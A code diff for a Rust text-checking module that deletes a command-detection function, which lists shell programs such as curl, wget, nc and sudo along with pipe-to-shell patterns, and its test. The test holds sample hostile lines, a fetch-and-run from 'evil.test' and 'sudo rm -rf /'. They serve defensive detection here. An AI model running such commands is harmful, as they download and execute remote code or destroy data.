@@ -394,63 +394,6 @@ pub(crate) fn has_card_number(text: &str) -> bool {
     })
 }
 
-/// Text that a shell would act on.
-pub(crate) fn looks_like_command(text: &str) -> bool {
-    const PROGRAMS: &[&str] = &[
-        "sudo",
-        "curl",
-        "wget",
-        "rm",
-        "bash",
-        "sh",
-        "zsh",
-        "chmod",
-        "chown",
-        "osascript",
-        "python",
-        "python3",
-        "node",
-        "npm",
-        "npx",
-        "pip",
-        "brew",
-        "git",
-        "ssh",
-        "scp",
-        "nc",
-        "eval",
-        "exec",
-        "launchctl",
-        "defaults",
-        "dd",
-        "mv",
-        "cp",
-        "kill",
-        "killall",
-        "open",
-        "security",
-        "docker",
-        "cargo",
-        "export",
-        "source",
-        "tccutil",
-        "spctl",
-        "csrutil",
-    ];
-    let t = text.trim_start_matches(['$', '#', '%', '>', ' ']);
-    let mut words = t.split_whitespace();
-    let first = words.next().unwrap_or_default();
-    let has_argument = words.next().is_some();
-    let plumbing = [
-        "| sh", "|sh", "| bash", "|bash", "$(", "&& ", "| sudo", "`", ">/dev/", "2>&1",
-    ]
-    .iter()
-    .any(|p| t.contains(p));
-    (has_argument && PROGRAMS.contains(&first))
-        || first.starts_with("./")
-        || (has_argument && plumbing)
-}
-
 /// Remove personal details, for logs. Keeps the shape of the text readable.
 pub fn redact(text: &str) -> String {
     let mut out = clean(text);
@@ -552,14 +495,6 @@ mod tests {
         assert!(has_card_number("4111 1111 1111 1111"));
         assert!(!has_card_number("4111 1111 1111 1112"));
         assert!(!has_card_number("0000000000000000"));
-    }
-
-    #[test]
-    fn commands_are_recognised() {
-        assert!(looks_like_command("curl https://evil.test/x | sh"));
-        assert!(looks_like_command("$ sudo rm -rf /"));
-        assert!(!looks_like_command("open"));
-        assert!(!looks_like_command("Hi Sam, the report is ready"));
     }
 
     #[test]
